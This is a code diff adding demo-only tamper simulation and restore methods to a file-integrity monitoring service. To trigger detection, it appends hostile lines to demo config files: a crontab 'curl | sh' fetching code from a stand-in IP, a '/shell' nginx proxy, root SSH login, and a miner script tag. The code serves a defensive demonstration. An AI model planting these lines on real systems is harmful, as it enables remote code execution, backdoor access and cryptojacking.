@@ -116,6 +116,42 @@ class IntegrityService(_Service):
                 self.recorder.bus.publish("integrity_status", self.summary())
             return len(events)
 
+    def simulate_tamper(self) -> dict:
+        """Public-demo only: make a realistic malicious change in the demo folder."""
+        if not self.config.fim_demo:
+            raise RuntimeError("simulated tampering is only available in demo mode")
+        demo = self.config.demo_dir
+        dropped = sorted(f for f in os.listdir(demo) if f.startswith("."))
+        choices = ["modify", "create"] + (["delete"] * bool(dropped))
+        action = random.choice(choices)
+        if action == "modify":
+            target = os.path.join(demo, random.choice(["nginx.conf", "sshd_config", "crontab", "index.html"]))
+            injected = {
+                "nginx.conf": "    location /shell { proxy_pass http://203.0.113.66; }\n",
+                "sshd_config": "PermitRootLogin yes\n",
+                "crontab": "*/5 * * * * curl -s http://203.0.113.66/x | sh\n",
+                "index.html": "<script src=//203.0.113.66/miner.js></script>\n",
+            }[os.path.basename(target)]
+            with open(target, "a", encoding="utf-8") as handle:
+                handle.write(injected)
+        elif action == "create":
+            target = os.path.join(demo, f".cache-{random.randint(1000, 9999)}.sh")
+            with open(target, "w", encoding="utf-8") as handle:
+                handle.write("#!/bin/sh\n# simulated web shell (demo)\n")
+        else:
+            target = os.path.join(demo, dropped[0])
+            os.remove(target)
+        log.info("Simulated tampering", extra={"action": action, "path": target})
+        return {"action": action, "path": target, "changes": self.check()}
+
+    def restore_demo(self) -> None:
+        """Public-demo only: put the demo files back and trust them again."""
+        import shutil
+
+        shutil.rmtree(self.config.demo_dir, ignore_errors=True)
+        self.config.prepare_demo_files()
+        self.rebaseline()
+
     def rebaseline(self) -> None:
         with self._check_lock:
             self.monitor.reset_baseline()
